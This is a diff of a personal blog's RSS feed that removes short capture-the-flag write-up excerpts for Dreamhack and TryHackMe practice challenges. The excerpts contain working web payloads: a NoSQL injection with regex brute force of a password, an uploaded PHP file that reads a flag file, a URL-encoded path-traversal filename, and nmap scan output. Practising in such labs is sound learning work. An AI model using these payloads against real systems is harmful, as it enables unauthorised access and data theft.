-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261117103548.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-i thought that i can modify a certain field using this syntax but it was not the case, ignore this.&lt;br&gt;
-we need to xss , create another account with this playload as the email value:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Mango - Dreamhack</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/mango---dreamhack/</link>
-      <pubDate>Thu, 12 Nov 2026 11:52:40 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/mango---dreamhack/</guid>
-      
-      <description>&lt;p&gt;link: &lt;a href=&#34;https://dreamhack.io/wargame/challenges/90&#34;&gt;https://dreamhack.io/wargame/challenges/90&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;by the name of the challenge and the principle suggested to solve this room , we can deduce that we have to perform a NoSql injection:&lt;/p&gt;
-&lt;p&gt;we know what we can login as guest , with pass guest , which works.&lt;br&gt;
-we can modify the payload to &lt;code&gt;uid[$ne]=something&amp;amp;upw[$regex]=^D[Hh]\{&lt;/code&gt;&lt;br&gt;
-this basically means that we want all items that does not match uid=something and a upw of length of 32 (we know the password length from the description)&lt;br&gt;
-i used burp for this :&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112135242.png&#34; alt=&#34;&#34;&gt;
- and we have admin , this means that our presuption is true&lt;br&gt;
-now we can continue to bruteforce one by one character the upw , which takes kinda much&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112140659.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-the next photo series present the workflow , go to intruder , find a new character , add it to the payload and decrement the multiplication factor of &lt;code&gt;.&lt;/code&gt; , but this will take forever&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112140909.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112140947.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112141017.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Jackpot</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot/</link>
-      <pubDate>Thu, 12 Nov 2026 11:35:18 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot/</guid>
-      
-      <description>&lt;p&gt;link:&lt;a href=&#34;https://tryhackme.com/room/jackpot&#34;&gt;https://tryhackme.com/room/jackpot&lt;/a&gt;&lt;br&gt;
-Description:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;A branch ATM at &amp;#34;Earth&amp;#39;s National Bank&amp;#34; has been pulled off the network for forensic review after a string of unexplained cash-outs. The maintenance interface it exposes was only ever meant for engineers on the branch LAN, but it was left reachable, and it speaks the machine&amp;#39;s native hardware language with no authentication worth the name.
-
-The cash dispenser doesn&amp;#39;t care about cards, PINs, or transactions. It only cares whether something fluent in its protocol is giving it orders. Evaluate the exposed terminal, learn how its software talks to the hardware, and see if you can convince it to empty every cassette.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;3 ports opened on the first scan&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Jackpot</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-1/</link>
-      <pubDate>Thu, 12 Nov 2026 10:47:54 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-1/</guid>
-      
-      <description>&lt;p&gt;link:&lt;a href=&#34;https://tryhackme.com/room/jackpot&#34;&gt;https://tryhackme.com/room/jackpot&lt;/a&gt;&lt;br&gt;
-Description:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;A branch ATM at &amp;#34;Earth&amp;#39;s National Bank&amp;#34; has been pulled off the network for forensic review after a string of unexplained cash-outs. The maintenance interface it exposes was only ever meant for engineers on the branch LAN, but it was left reachable, and it speaks the machine&amp;#39;s native hardware language with no authentication worth the name.
-
-The cash dispenser doesn&amp;#39;t care about cards, PINs, or transactions. It only cares whether something fluent in its protocol is giving it orders. Evaluate the exposed terminal, learn how its software talks to the hardware, and see if you can convince it to empty every cassette.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;3 ports opened on the first scan&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Jackpot</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-2/</link>
-      <pubDate>Thu, 12 Nov 2026 10:47:54 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/jackpot-2/</guid>
-      
-      <description>&lt;p&gt;link:&lt;a href=&#34;https://tryhackme.com/room/jackpot&#34;&gt;https://tryhackme.com/room/jackpot&lt;/a&gt;&lt;br&gt;
-Description:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;A branch ATM at &amp;#34;Earth&amp;#39;s National Bank&amp;#34; has been pulled off the network for forensic review after a string of unexplained cash-outs. The maintenance interface it exposes was only ever meant for engineers on the branch LAN, but it was left reachable, and it speaks the machine&amp;#39;s native hardware language with no authentication worth the name.
-
-The cash dispenser doesn&amp;#39;t care about cards, PINs, or transactions. It only cares whether something fluent in its protocol is giving it orders. Evaluate the exposed terminal, learn how its software talks to the hardware, and see if you can convince it to empty every cassette.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;3 ports opened on the first scan&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Jackpot</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/jackpot/</link>
-      <pubDate>Thu, 12 Nov 2026 10:47:53 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/jackpot/</guid>
-      
-      <description>&lt;p&gt;link:&lt;a href=&#34;https://tryhackme.com/room/jackpot&#34;&gt;https://tryhackme.com/room/jackpot&lt;/a&gt;&lt;br&gt;
-Description:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;A branch ATM at &amp;#34;Earth&amp;#39;s National Bank&amp;#34; has been pulled off the network for forensic review after a string of unexplained cash-outs. The maintenance interface it exposes was only ever meant for engineers on the branch LAN, but it was left reachable, and it speaks the machine&amp;#39;s native hardware language with no authentication worth the name.
-
-The cash dispenser doesn&amp;#39;t care about cards, PINs, or transactions. It only cares whether something fluent in its protocol is giving it orders. Evaluate the exposed terminal, learn how its software talks to the hardware, and see if you can convince it to empty every cassette.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;3 ports opened on the first scan&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Dreamhack &gt; phpreg</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--phpreg/</link>
-      <pubDate>Thu, 12 Nov 2026 10:38:07 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--phpreg/</guid>
-      
-      <description>&lt;p&gt;link:https://dreamhack.io/wargame/challenges/873&lt;/p&gt;
-&lt;p&gt;access the page, u will be prompted to input a pass and username.&lt;br&gt;
-inspecting the step2.php we see the following :&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-php&#34; data-lang=&#34;php&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;          &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; ($_SERVER[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;REQUEST_METHOD&amp;#34;&lt;/span&gt;] &lt;span style=&#34;color:#f92672&#34;&gt;==&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;POST&amp;#34;&lt;/span&gt;) {
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            $input_name &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; $_POST[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;input1&amp;#34;&lt;/span&gt;] &lt;span style=&#34;color:#f92672&#34;&gt;?&lt;/span&gt; $_POST[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;input1&amp;#34;&lt;/span&gt;] &lt;span style=&#34;color:#f92672&#34;&gt;:&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;&amp;#34;&lt;/span&gt;;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            $input_pw &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; $_POST[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;input2&amp;#34;&lt;/span&gt;] &lt;span style=&#34;color:#f92672&#34;&gt;?&lt;/span&gt; $_POST[&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;input2&amp;#34;&lt;/span&gt;] &lt;span style=&#34;color:#f92672&#34;&gt;:&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;&amp;#34;&lt;/span&gt;;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            &lt;span style=&#34;color:#75715e&#34;&gt;// pw filtering
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;preg_match&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;/[a-zA-Z]/&amp;#34;&lt;/span&gt;, $input_pw)) {
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;              &lt;span style=&#34;color:#66d9ef&#34;&gt;echo&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;alphabet in the pw :(&amp;#34;&lt;/span&gt;;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            }
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            &lt;span style=&#34;color:#66d9ef&#34;&gt;else&lt;/span&gt;{
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;              $name &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;preg_replace&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;/nyang/i&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;&amp;#34;&lt;/span&gt;, $input_name);
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;              $pw &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;preg_replace&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;/\d*\@\d{2,3}(31)+[^0-8&lt;/span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;\&amp;#34;&lt;/span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;]\!/&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;d4y0r50ng&amp;#34;&lt;/span&gt;, $input_pw);
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;              
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;              &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; ($name &lt;span style=&#34;color:#f92672&#34;&gt;===&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;dnyang0310&amp;#34;&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;&amp;amp;&amp;amp;&lt;/span&gt; $pw &lt;span style=&#34;color:#f92672&#34;&gt;===&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;d4y0r50ng+1+13&amp;#34;&lt;/span&gt;) {
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;                &lt;span style=&#34;color:#66d9ef&#34;&gt;echo&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;&amp;lt;h4&amp;gt;Step 2 : Almost done...&amp;lt;/h4&amp;gt;&amp;lt;div class=&amp;#34;door_box&amp;#34;&amp;gt;&amp;lt;div class=&amp;#34;door_black&amp;#34;&amp;gt;&amp;lt;/div&amp;gt;&amp;lt;div class=&amp;#34;door&amp;#34;&amp;gt;&amp;lt;div class=&amp;#34;door_cir&amp;#34;&amp;gt;&amp;lt;/div&amp;gt;&amp;lt;/div&amp;gt;&amp;lt;/div&amp;gt;&amp;#39;&lt;/span&gt;;
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;basically what happens here is that our input in modifyed using regex so we have to bypass this.&lt;br&gt;
-our username has to be &lt;code&gt;dnnyangyang0310&lt;/code&gt; because the first &lt;code&gt;nyang&lt;/code&gt; will be removed, and the password has to be &lt;code&gt;@12319!+1+13&lt;/code&gt; because the &lt;code&gt;@12319!&lt;/code&gt; will be replaced with &lt;code&gt;d4y0r50ng&lt;/code&gt;&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Dreamhack &gt; image-storage</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--image-storage/</link>
-      <pubDate>Thu, 12 Nov 2026 10:00:35 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--image-storage/</guid>
-      
-      <description>&lt;p&gt;link :https://dreamhack.io/wargame/challenges/38&lt;/p&gt;
-&lt;p&gt;just upload a php file with the content :&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-php&#34; data-lang=&#34;php&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;&amp;lt;?&lt;/span&gt;&lt;span style=&#34;color:#a6e22e&#34;&gt;php&lt;/span&gt; &lt;span style=&#34;color:#66d9ef&#34;&gt;echo&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;file_get_contents&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;/flag.txt&amp;#39;&lt;/span&gt;); &lt;span style=&#34;color:#75715e&#34;&gt;?&amp;gt;&lt;/span&gt;&lt;span style=&#34;color:#960050;background-color:#1e0010&#34;&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;then access it via list page&lt;br&gt;
-in my first try i overcomplicated things using a php rev shell and it did not work probably because of some security filters.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Dreamhack &gt; ex-reg-ex</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--ex-reg-ex/</link>
-      <pubDate>Thu, 12 Nov 2026 09:48:52 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--ex-reg-ex/</guid>
-      
-      <description>&lt;p&gt;link : &lt;a href=&#34;https://dreamhack.io/wargame/challenges/834&#34;&gt;https://dreamhack.io/wargame/challenges/834&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;the webserver displayes the following :&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261112115007.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-at first i tried to obtain the flag using reg ex without looking at the app.py code with the following payload :&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code class=&#34;language-regex&#34; data-lang=&#34;regex&#34;&gt;SpongeBoB@DH\{[A-Za-z][A-Za-z][A-Za-z][A-Za-z][A-Za-z]\}
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;it did not work , i thought that the flag should be displayed using a regex expression&lt;br&gt;
-then i inspected the app.py code , the interesting part is bellow :&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-python&#34; data-lang=&#34;python&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;try&lt;/span&gt;:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    FLAG &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; open(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;./flag.txt&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;r&amp;#34;&lt;/span&gt;)&lt;span style=&#34;color:#f92672&#34;&gt;.&lt;/span&gt;read()      
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;except&lt;/span&gt;:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    FLAG &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;[**FLAG**]&amp;#34;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#a6e22e&#34;&gt;@app.route&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;/&amp;#34;&lt;/span&gt;, methods &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; [&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;GET&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;POST&amp;#34;&lt;/span&gt;])
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;def&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;index&lt;/span&gt;():
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    input_val &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;&amp;#34;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; request&lt;span style=&#34;color:#f92672&#34;&gt;.&lt;/span&gt;method &lt;span style=&#34;color:#f92672&#34;&gt;==&lt;/span&gt; &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;POST&amp;#34;&lt;/span&gt;:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        input_val &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; request&lt;span style=&#34;color:#f92672&#34;&gt;.&lt;/span&gt;form&lt;span style=&#34;color:#f92672&#34;&gt;.&lt;/span&gt;get(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;input_val&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;&amp;#34;&lt;/span&gt;)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        m &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; re&lt;span style=&#34;color:#f92672&#34;&gt;.&lt;/span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;match&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;r&lt;/span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;dr\w{5,7}e\d+am@[a-z]{3,7}\.\w+&amp;#39;&lt;/span&gt;, input_val)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        &lt;span style=&#34;color:#66d9ef&#34;&gt;if&lt;/span&gt; m:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;            &lt;span style=&#34;color:#66d9ef&#34;&gt;return&lt;/span&gt; render_template(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;index.html&amp;#34;&lt;/span&gt;, pre_txt&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;input_val, flag&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;FLAG)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    &lt;span style=&#34;color:#66d9ef&#34;&gt;return&lt;/span&gt; render_template(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;index.html&amp;#34;&lt;/span&gt;, pre_txt&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;input_val, flag&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#39;?&amp;#39;&lt;/span&gt;)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;the input has to match &lt;code&gt;&#39;dr\w{5,7}e\d+am@[a-z]{3,7}\.\w+&#39;&lt;/code&gt; which translated from regex means:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Dreamhack - file-download-1</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack---file-download-1/</link>
-      <pubDate>Tue, 10 Nov 2026 10:01:40 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack---file-download-1/</guid>
-      
-      <description>&lt;p&gt;link :https://dreamhack.io/wargame/challenges/37&lt;br&gt;
-access the website&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261110120255.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-click on &lt;code&gt;Upload My Memo&lt;/code&gt;&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261110120331.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-in the &lt;code&gt;Filename&lt;/code&gt; field input &lt;code&gt;%2E%2E%2Fflag%2Epy&lt;/code&gt; , content put whatever you want, go back , and access the new memo created&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261110120445.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-the flag is displayed here :&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261110120514.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>agentT</title>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/agentt/</link>
-      <pubDate>Tue, 27 Oct 2026 09:05:30 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/agentt/</guid>
       
-      <description>&lt;p&gt;very lazy room , on thm the time estimated in 10 minutes , i think it takes only tree&lt;br&gt;
-run nmap to enumerate&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;nmap 10.10.197.199 -sV -sC`
-
-Starting Nmap 7.93 ( https://nmap.org )
-
-PORT STATE SERVICE VERSION`
-
-80/tcp open http PHP cli server 5.5 or later (PHP 8.1.0-dev)`
-
-|_http-title: Admin Dashboard
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;the only port opened in 80 , and we see the php version as being 8.1.0&lt;br&gt;
-we dont even need to access the site for this one&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Hammer</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/hammer/</link>
-      <pubDate>Sat, 24 Oct 2026 07:06:51 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/hammer/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/convertmyvideo/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/convertmyvideo/</guid>
       
-      <description>&lt;p&gt;first port scan&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;┌──(k㉿kali)-[~]
-└─ nmap -p- 10.112.178.233
-Starting Nmap 7.99 ( https://nmap.org ) at 2026-10-24 10:07 +0300
-Stats: 0:00:04 elapsed; 0 hosts completed (1 up), 1 undergoing SYN Stealth Scan
-SYN Stealth Scan Timing: About 23.31% done; ETC: 10:07 (0:00:16 remaining)
-Stats: 0:00:05 elapsed; 0 hosts completed (1 up), 1 undergoing SYN Stealth Scan
-SYN Stealth Scan Timing: About 30.72% done; ETC: 10:07 (0:00:14 remaining)
-Stats: 0:00:06 elapsed; 0 hosts completed (1 up), 1 undergoing SYN Stealth Scan
-SYN Stealth Scan Timing: About 34.25% done; ETC: 10:07 (0:00:12 remaining)
-Nmap scan report for 10.112.178.233 (10.112.178.233)
-Host is up (0.034s latency).
-Not shown: 65533 closed tcp ports (reset)
-PORT     STATE SERVICE
-22/tcp   open  ssh
-1337/tcp open  waste
-
-Nmap done: 1 IP address (1 host up) scanned in 14.61 seconds
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;waster service :&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>lofi</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/lofi/</link>
-      <pubDate>Thu, 22 Oct 2026 12:52:50 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/lofi/</guid>
-      
-      <description>&lt;p&gt;desc:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;Want to hear some lo-fi beats, to relax or study to? We&amp;#39;ve got you covered! 
-
-  
-
-**Access this challenge** by deploying both the vulnerable machine by pressing the green &amp;#34;Start Lab Machine&amp;#34; button located within this task, and the TryHackMe AttackBox by pressing the  &amp;#34;Start AttackBox&amp;#34; button located at the top-right of the page.
-
-Navigate to the following URL using the AttackBox: [http://MACHINE_IP](http://machine_ip/) and find the flag in the **root of the filesystem.**
-
-  
-
-Check out similar content on TryHackMe:
-
-- [LFI Path Traversal](https://tryhackme.com/r/room/filepathtraversal)
-- [File Inclusion](https://tryhackme.com/room/fileinc)
-
-**Note:** The web page does load some elements from external sources. However, they do not interfere with the completion of the room.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;link:https://tryhackme.com/room/lofi&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Corridor</title>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/corridor/</link>
-      <pubDate>Thu, 22 Oct 2026 11:15:56 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/corridor/</guid>
       
-      <description>&lt;p&gt;link: &lt;a href=&#34;https://tryhackme.com/room/corridor&#34;&gt;https://tryhackme.com/room/corridor&lt;/a&gt;&lt;br&gt;
-desc :&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;You have found yourself in a strange corridor. Can you find your way back to where you came?  
-
-In this challenge, you will explore potential IDOR vulnerabilities. Examine the URL endpoints you access as you navigate the website and note the hexadecimal values you find (they look an awful lot like a _hash_, don&amp;#39;t they?). This could help you uncover website locations you were not expected to access.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;accessing the site we see a long corridor with different doors , every door is a link , to a hashed url ,&lt;br&gt;
-this is the list&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Neighbour</title>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack---file-download-1/</link>
